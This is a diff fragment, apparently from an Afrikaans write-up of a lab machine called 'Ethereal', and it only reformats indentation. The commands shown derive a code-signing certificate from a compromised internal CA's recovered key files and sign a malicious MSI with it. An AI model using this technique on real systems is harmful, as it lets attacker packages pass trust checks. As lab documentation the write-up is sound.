@@ -53,8 +53,8 @@ light.exe -out C:\tmp\Ethereal\rick.msi C:\tmp\wix.wixobj
 Die teikenwerkvloei het packages aanvaar wat deur ’n gekompromitteerde interne CA onderteken is. Die verslag het ’n signing certificate van die herstelde `MyCA.cer`/`MyCA.pvk` afgelei, ’n PFX geskep en die MSI onderteken:<sup>[[1]](#references)</sup>
 ```powershell
 makecert.exe -n "CN=Ethereal" -pe -cy end `
--ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
--sv C:\tmp\rick.pvk C:\tmp\rick.cer
+  -ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
+  -sv C:\tmp\rick.pvk C:\tmp\rick.cer
 pvk2pfx.exe -pvk C:\tmp\rick.pvk -spc C:\tmp\rick.cer -pfx C:\tmp\rick.pfx
 signtool.exe sign /f C:\tmp\rick.pfx C:\tmp\Ethereal\rick.msi
 ```
